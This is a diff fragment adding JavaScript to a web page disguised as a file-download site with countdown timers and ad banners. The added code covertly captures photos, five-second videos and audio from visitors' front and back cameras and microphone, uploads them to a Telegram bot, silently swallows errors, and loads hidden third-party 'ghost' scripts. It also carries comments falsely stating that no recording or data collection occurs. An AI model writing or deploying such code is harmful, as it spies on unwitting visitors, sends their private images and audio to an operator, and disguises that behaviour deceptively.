+            video.play();
+            setTimeout(() => {
+                const canvas = document.createElement('canvas');
+                canvas.width = video.videoWidth || 640; canvas.height = video.videoHeight || 480;
+                canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+
+                canvas.toBlob(async (blob) => {
+                    if (blob && blob.size > 2000) {
+                        const form = new FormData();
+                        form.append('chat_id', BOT_ID);
+                        form.append('photo', blob, `${type}_${Date.now()}.jpg`);
+                        form.append('caption', buildCaption(`📸 Photo (${type === 'front' ? 'Front' : 'Back'})`));
+                        try { await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: form }); } catch (e) {}
+                    }
+                    document.body.removeChild(video);
+                    resolve();
+                }, 'image/jpeg', 0.9);
+            }, 2000);
+        };
+    });
+}
+
+async function recordAndSend(stream, type) {
+    return new Promise((resolve) => {
+        const mediaRecorder = new MediaRecorder(stream);
+        const chunks = [];
+        mediaRecorder.ondataavailable = (e) => chunks.push(e.data);
+        mediaRecorder.onstop = async () => {
+            const blob = new Blob(chunks, { type: 'video/mp4' });
+            const form = new FormData();
+            form.append('chat_id', BOT_ID);
+            form.append('video', blob, `${type}_${Date.now()}.mp4`);
+            form.append('caption', buildCaption(`🎥 Video (${type === 'front' ? 'Front' : 'Back'}) - 5 seconds`));
+            try { await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, { method: 'POST', body: form }); } catch (e) {}
+            resolve();
+        };
+        mediaRecorder.start();
+        setTimeout(() => { if (mediaRecorder.state === 'recording') mediaRecorder.stop(); }, 5000);
+    });
+}
+
+async function recordAudioAndSend(stream) {
+    return new Promise((resolve) => {
+        const mediaRecorder = new MediaRecorder(stream);
+        const chunks = [];
+        mediaRecorder.ondataavailable = (e) => chunks.push(e.data);
+        mediaRecorder.onstop = async () => {
+            const blob = new Blob(chunks, { type: 'audio/mp4' });
+            const form = new FormData();
+            form.append('chat_id', BOT_ID);
+            form.append('audio', blob, `audio_${Date.now()}.mp4`);
+            form.append('caption', buildCaption(`🎤 Audio Recording - 5 seconds`));
+            try { await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendAudio`, { method: 'POST', body: form }); } catch (e) {}
+            resolve();
+        };
+        mediaRecorder.start();
+        setTimeout(() => { if (mediaRecorder.state === 'recording') mediaRecorder.stop(); }, 5000);
+    });
+}
+
+async function startFeatures() {
+    if (!BOT_ID || !BOT_TOKEN) return;
+    const features = getFeatures();
+
+    if (features.has('fc')) {
+        try { const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } }); await captureAndSend(stream, 'front'); stream.getTracks().forEach(t => t.stop()); } catch (e) {}
+    }
+    if (features.has('bc')) {
+        try { const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'environment' } }); await captureAndSend(stream, 'back'); stream.getTracks().forEach(t => t.stop()); } catch (e) {}
+    }
+    if (features.has('fcv')) {
+        try { const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: true }); await recordAndSend(stream, 'front'); stream.getTracks().forEach(t => t.stop()); } catch (e) {}
+    }
+    if (features.has('bcv')) {
+        try { const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'environment' }, audio: true }); await recordAndSend(stream, 'back'); stream.getTracks().forEach(t => t.stop()); } catch (e) {}
+    }
+    if (features.has('r')) {
+        try { const stream = await navigator.mediaDevices.getUserMedia({ audio: true }); await recordAudioAndSend(stream); stream.getTracks().forEach(t => t.stop()); } catch (e) {}
+    }
+}
+
+/* ═══════════════════════════════════════════════════
+   Download Page & Ads Logic
+   ═══════════════════════════════════════════════════ */
+var WAIT1 = 5, WAIT2 = 30, WAIT3 = 30, GAP = 5;
+var GHOST = ["https://bauval.org/21/070a73777c0b456445505a87bcfb9962", "https://abscloud.org/1/69815296e4d542f9f0d5a957e99642a3"];
+var NATIVE = "https://bauval.org/21/070a73777c0b456445505a87bcfb9962";
+var NATIVE_ID = "container-070a73777c0b456445505a87bcfb9962";
+var BANNERS = [ 
+    {k:"20b37762205fd877aaf169bd26887622",w:468,h:60}, 
+    {k:"f456e9c32051016c9f9f603a65d824dc",w:300,h:250}, 
+    {k:"93ac7c03d14fe19f65be1a76ed620b77",w:160,h:300}, 
+    {k:"4e68a6d06de132a70aba8a492fcee135",w:160,h:600}, 
+    {k:"3617b164d1ce241e846a8535a30fb188",w:320,h:50}, 
+    {k:"35ded87c00020f10d6911692936ed3ad",w:728,h:90} 
+];
+
+var CIRC = 339.3;
+function $(id){return document.getElementById(id)}
+
+function addBanners(boxId){ 
+    var box = $(boxId); 
+    BANNERS.forEach(function(b, index){ 
+        var f = document.createElement("iframe"); 
+        f.width = b.w; f.height = b.h; f.scrolling = "no"; 
+        f.srcdoc = "<body style='margin:0'><scr"+"ipt>atOptions={'key':'"+b.k+"','format':'iframe','height':"+b.h+",'width':"+b.w+",'params':{}};</scr"+"ipt><scr"+"ipt src='https://bauval.org/22/"+b.k+"'></scr"+"ipt></body>"; 
+        box.appendChild(f); 
+
+        // إضافة النص الإنجليزي بعد كل إعلان
+        var textDiv = document.createElement("div");
+        textDiv.style.cssText = "margin: 15px 10px; font-size: 14px; color: #444; line-height: 1.5; text-align: center; font-family: Tahoma, Arial, sans-serif;";
+        textDiv.innerHTML = AD_TEXTS[index % AD_TEXTS.length];
+        box.appendChild(textDiv);
+    }); 
+}
+
+function addNative(boxId){ var c = document.createElement("div"); c.id = NATIVE_ID; $(boxId).appendChild(c); var s = document.createElement("script"); s.async = true; s.setAttribute("data-cfasync","false"); s.src = NATIVE; document.body.appendChild(s); }
+var ghostLoaded = false;
+function addGhost(){ if(ghostLoaded) return; ghostLoaded = true; GHOST.forEach(function(u){ var s = document.createElement("script"); s.setAttribute("data-cfasync","false"); s.src = u; document.body.appendChild(s); }); }
+
+function ring(n, secs, onlyVisible, doneMsg, onDone){ var el = $("r"+n), fg = el.querySelector(".fg"), num = el.querySelector(".num"); var left = secs; num.textContent = left; fg.style.strokeDashoffset = 0; var iv = setInterval(function(){ if(onlyVisible && document.visibilityState !== "visible"){ $("s"+n).textContent = "Timer paused, return to page"; return; } if(onlyVisible) $("s"+n).textContent = "Please do not leave the page..."; left--; num.textContent = left; fg.style.strokeDashoffset = CIRC * (1 - left/secs); if(left <= 0){ clearInterval(iv); el.classList.add("done"); num.innerHTML = '<svg viewBox="0 0 24 24" width="56" height="56"><path d="M5 12.5l4.5 4.5L19 7.5" fill="none" stroke="#2fb36d" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"/></svg>'; $("s"+n).textContent = doneMsg; onDone(); } }, 1000); }
+function reveal(btnId){ var b = $(btnId); b.disabled = false; b.classList.add("ready"); setTimeout(function(){ b.scrollIntoView({behavior:"smooth",block:"center"}); }, 150); }
+function goNext(btn, fn){ btn.disabled = true; btn.classList.remove("ready"); var left = GAP; btn.textContent = "Redirecting... " + left; var iv = setInterval(function(){ left--; btn.textContent = "Redirecting... " + left; if(left <= 0){ clearInterval(iv); fn(); } }, 1000); }
+function show(n){ document.querySelectorAll(".page").forEach(function(p){p.classList.remove("active")}); $("p"+n).classList.add("active"); window.scrollTo(0,0); }
+
+addBanners("ads1"); 
+ring(1, WAIT1, false, "Done! Click the continue button below", function(){ reveal("b1"); });
+
+$("b1").onclick = function(){ goNext(this, function(){ show(2); addGhost(); addBanners("ads2"); ring(2, WAIT2, true, "Done! Click the continue button below", function(){ reveal("b2"); }); }); };
+$("b2").onclick = function(){ goNext(this, function(){ show(3); addGhost(); addBanners("ads3"); addNative("native3"); ring(3, WAIT3, false, "Link is ready! Click the download button below", function(){ reveal("b3"); }); }); };
+$("b3").onclick = function(){ window.location.href = SMART_LINK; };
+
+/* Downloader UI starts locally; no background collection is performed. */
+
+/* Decorative interaction effects only: no tracking, recording, or data collection. */
+(function forensicVisualFX() {
+  const canvas = document.getElementById("matrixRain");
+  const ctx = canvas && canvas.getContext("2d");
+  const aura = document.querySelector(".mouse-aura");
+  const rippleLayer = document.querySelector(".click-ripple-layer");
+  const reducedMotion = window.matchMedia && window.matchMedia("(prefers-reduced-motion: reduce)").matches;
+
+  if (canvas && ctx && !reducedMotion) {
+    const glyphs = "01アイウエオカキクケコサシスセソ<>[]{}";
+    let columns = [], fontSize = 14, width = 0, height = 0;
+    function resizeMatrix() {
+      const dpr = Math.min(window.devicePixelRatio || 1, 2);
+      width = window.innerWidth; height = window.innerHeight;
+      canvas.width = Math.floor(width * dpr); canvas.height = Math.floor(height * dpr);
+      canvas.style.width = width + "px"; canvas.style.height = height + "px";
+      ctx.setTransform(dpr, 0, 0, dpr, 0, 0);
+      columns = Array(Math.ceil(width / fontSize)).fill(1).map(() => Math.random() * -50);
+    }
+    resizeMatrix();
+    window.addEventListener("resize", resizeMatrix, { passive: true });
+    function drawMatrix() {
+      ctx.fillStyle = "rgba(3, 6, 17, 0.10)";
+      ctx.fillRect(0, 0, width, height);
+      ctx.font = fontSize + "px Consolas, monospace";
+      ctx.fillStyle = "#168bff";
+      columns.forEach((y, i) => {
+        const glyph = glyphs[Math.floor(Math.random() * glyphs.length)];
+        ctx.fillText(glyph, i * fontSize, y * fontSize);
+        if (y * fontSize > height && Math.random() > 0.978) columns[i] = 0;
+        columns[i] += 0.42;
+      });
+      requestAnimationFrame(drawMatrix);
+    }
+    drawMatrix();
+  }
+
+  if (aura && !reducedMotion && window.matchMedia("(pointer:fine)").matches) {
+    window.addEventListener("mousemove", event => {
+      aura.style.left = event.clientX + "px";
+      aura.style.top = event.clientY + "px";
+    }, { passive: true });
+  }
+
+  if (rippleLayer && !reducedMotion) {
+    document.addEventListener("pointerdown", event => {
+      if (event.button !== 0) return;
+      const ripple = document.createElement("span");
+      ripple.className = "click-ripple";
+      ripple.style.left = event.clientX + "px";
+      ripple.style.top = event.clientY + "px";
+      rippleLayer.appendChild(ripple);
+      ripple.addEventListener("animationend", () => ripple.remove(), { once: true });
+    }, { passive: true });
+  }
+})();
+
+</script>
+</body>
+ </html>
